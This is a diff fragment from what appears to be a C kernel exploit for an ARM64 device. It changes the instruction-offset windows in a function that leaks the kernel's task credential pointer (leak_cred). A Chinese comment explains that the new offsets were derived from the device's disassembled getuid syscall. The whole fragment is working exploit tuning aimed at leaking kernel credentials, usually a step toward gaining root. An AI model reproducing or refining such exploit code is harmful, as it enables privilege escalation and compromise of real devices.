@@ -1326,8 +1326,13 @@ static int leak_current_v3(void)
 static uint64_t leak_cred(void)
 {
     enum { N = 120000, NW = 6 };
-    static const uint64_t win[NW] = { 0x5cb94ULL, 0x5cb98ULL, 0x5cbb4ULL,
-                                      0x5cbb8ULL, 0x5cbd4ULL, 0x5cbd8ULL };
+    /* ★A568: 设备内核 __arm64_sys_getuid = 0xffffff80080d4bfc（syms.txt 实测），反汇编为
+     *   +0x08 ldr x8,[x8,#2040]   ← x8 = task->cred
+     *   +0x10 ldr w8,[x8,#4]      ← 此时 x8 仍 = cred
+     * ⇒ 正确窗口（相对 g_text=0xffffff8008080000）= 0x54c08 / 0x54c0c
+     * 原 win[] 的 0x5cb94 系列是别的构建留下的，导致设备上永远采不到 ⇒ leak_cred 失败。 */
+    static const uint64_t win[NW] = { 0x54c08ULL, 0x54c0cULL, 0x54c04ULL,
+                                      0x54c10ULL, 0x54c14ULL, 0x54c18ULL };
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t vals[64];
     int cnt[64];
